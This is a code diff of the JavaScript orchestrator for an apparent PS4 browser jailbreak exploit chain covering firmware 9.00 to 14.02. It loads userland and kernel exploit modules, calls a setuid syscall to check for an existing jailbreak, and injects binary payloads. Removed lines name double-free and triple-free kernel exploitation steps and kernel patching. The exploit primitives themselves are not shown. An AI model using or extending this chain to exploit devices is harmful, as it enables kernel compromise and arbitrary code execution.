@@ -1,167 +1,133 @@
-function load_script(src, remote = true, transfer = []) {
+const logger = {
+  verbose: true, // enable for debug logs
+
+  init() {
+    this.console = document.getElementById('console');
+  },
+  info(msg) {
+    this.log('[+]', `${msg}`);
+  },
+  error(msg) {
+    this.log('[-]', `${msg}`);
+  },
+  debug(msg) {
+    if (this.verbose) this.log('[*]', `${msg}`);
+  },
+  log(prefix, msg) {
+    if (!this.console) return;
+
+    this.console.append(`${prefix} ${String(msg).replace(/\n/g, `\n${prefix} `)}\n`);
+    this.console.scrollTop = this.console.scrollHeight;
+  },
+};
+
+window.onerror = function (message, source, line, column, error) {
+  let msg = message;
+
+  if (error && error.stack) {
+    msg += `\n${error.stack}`;
+  } else {
+    msg += `\n@${source}:${line}:${column}`;
+  }
+
+  logger.error(msg);
+  return true;
+};
+
+window.onunhandledrejection = function (event) {
+  const err = event.reason;
+
+  let msg = err && err.message ? err.message : String(err);
+
+  if (err && err.stack) {
+    msg += `\n${err.stack}`;
+  }
+
+  logger.error(msg);
+};
+
+function load_script(src) {
   return new Promise((resolve, reject) => {
-    const script = document.createElement("script");
+    const script = document.createElement('script');
     script.src = src;
     script.onload = resolve;
-    script.onerror = reject;
+    script.onerror = () => {
+      reject(new Error(`Failed to load script: ${src}`));
+    };
     document.head.appendChild(script);
   });
 }
 
-function load_file_buffer(url) {
-  return new Promise((resolve, reject) => {
-    const xhr = new XMLHttpRequest();
-    xhr.open("GET", url, true);
-    xhr.responseType = "arraybuffer";
-    xhr.onload = function () {
-      if (xhr.status === 200 || xhr.status === 0) {
-        resolve(new Uint8Array(xhr.response));
-      } else {
-        reject(new Error(`Failed to load ${url} (HTTP ${xhr.status})`));
-      }
-    };
-    xhr.onerror = function () {
-      reject(new Error(`Network error loading ${url}`));
-    };
-    xhr.send();
-  });
+async function load_file(src) {
+  const res = await fetch(src);
+
+  if (!res.ok) {
+    throw new Error(`HTTP ${res.status}: ${src}`);
+  }
+
+  const buf = await res.arrayBuffer();
+  return new Uint8Array(buf);
+}
+
+// wobkot supports PS4 9.00 - 14.02 (afterglow) only in this build.
+function check_firmware() {
+  if (version.console !== 4) {
+    throw new Error(`PS${version.console} is not supported by this build !!`);
+  }
+
+  if (version.major < 9 || version.major > 14 || (version.major === 14 && version.minor > 2)) {
+    throw new Error(`${version} is not supported (needs PS4 9.00 - 14.02) !!`);
+  }
 }
 
 async function doJb() {
-  await load_script("src/misc.js");
-
   try {
+    logger.init();
+
+    await load_script('src/misc.js');
+
     version.init();
-    switch (version.console) {
-      case 4:
-        await load_script("src/ps4/constants.js");
-        await load_script("src/ps4/userland.js");
-        break;
-      case 5:
-        //TODO
-        break;
-      default:
-        logger.info(`Unsupported console ${version.console}`);
-    }
+    check_firmware();
 
-    logger.info("===USERLAND===");
+    await load_script('src/ps4/impl.js');
+    await load_script('src/userland.js');
+    await userland_main();
 
-    let rw = undefined;
-    if (arw.master === undefined) {
-      rw = await init_rw();
-    }
-
-    init_arw(rw);
-    init_rop();
-    init_syscalls();
-
-    logger.info("===END===");
-
-    await load_script("src/loader.js");
-    await load_script("src/workers.js");
-
-    switch (version.console) {
-      case 4:
-        await load_script("src/ps4/kernel.js");
-        break;
-      case 5:
-        //TODO
-        break;
-      default:
-        logger.info(`Unsupported console ${version.console}`);
-    }
-
-    // Check if system is already jailbroken
+    // Detect an already jailbroken console before running the kernel exploit.
+    fn.setuid = new NativeFunction(0x17, 'number');
     if (fn.setuid.invoke(0) === 0) {
-      logger.info("System is ALREADY jailbroken!");
-      if (typeof window.onExploitAlreadyDone === "function") {
+      logger.info('System is ALREADY jailbroken!');
+      if (typeof window.onExploitAlreadyDone === 'function') {
         window.onExploitAlreadyDone();
       }
       return;
     }
 
-    await load_script(`src/${exploitChain}.js`);
+    await load_script('src/kernel.js');
+    await kernel_main();
 
-    logger.info(`===${exploitChain.toUpperCase()}===`);
-
-    try {
-      if (exploitChain == "lapse") {
-        init();
-        await setup();
-        await double_free_reqs2();
-        leak_kaddrs();
-        double_free_reqs1();
-        make_karw();
-
-        // Increase reference counts for the pipes
-        inc_karw_pipe_refcnt();
-
-        logger.info("Corrupted context cleanup started...");
-
-        // Remove pktinfo pointers
-        remove_pktinfo_from_so(pktopts_twins[0]);
-
-        // Remove rthdr pointers
-        remove_rthdr_from_so(pktopts_twins[1]);
-        remove_rthdr_from_so(rthdr_twins[0]);
-
-        logger.info("Corrupted context cleanup completed !!");
-      } else {
-        init();
-        await setup();
-        await ucred_triple_free();
-        leak_kqueue();
-        await make_karw();
-
-        inc_karw_pipe_refcnt();
-
-        logger.info("Corrupted context cleanup started...");
-
-        // Remove rthdr pointers from triplets
-        for (let i = 0; i < triplets.length; i++) {
-          remove_rthdr_from_so(triplets[i]);
-        }
-
-        // Remove triple freed file from free list
-        remove_uaf_file();
-
-        logger.info("Corrupted context cleanup completed !!");
-      }
-    } finally {
-      cleanup();
-    }
-
-    find_all_proc();
-
-    jailbreak();
-
-    const kpatches_u8 = await load_file_buffer(`src/ps4/patches/${constants.KPATCH}`);
-    kernel_patches(kpatches_u8);
-
-    const bin_u8 = await load_file_buffer("src/payload.bin");
-    load_bin(bin_u8);
-
-    logger.info("===END===");
-    if (typeof window.onExploitSuccess === "function") {
+    logger.info('===END===');
+    if (typeof window.onExploitSuccess === 'function') {
       window.onExploitSuccess();
     }
   } catch (e) {
     logger.error(e.message);
     logger.error(e.stack);
-    if (typeof window.onExploitFail === "function") {
-      window.onExploitFail(e.message || "Execution error");
+    if (typeof window.onExploitFail === 'function') {
+      window.onExploitFail(e.message || 'Execution error');
     }
-    //mem.free_all();
   }
 }
 
 async function run_standalone_payload(payloadPath) {
   try {
     logger.info(`Loading standalone payload from ${payloadPath}...`);
-    const bin_u8 = await load_file_buffer(payloadPath);
-    load_bin(bin_u8);
+    await load_bin(await load_file(payloadPath));
     logger.info(`Successfully injected payload ${payloadPath} !!`);
   } catch (e) {
     logger.error(`Standalone payload error: ${e.message}`);
+    throw e;
   }
 }
+
+logger.init();
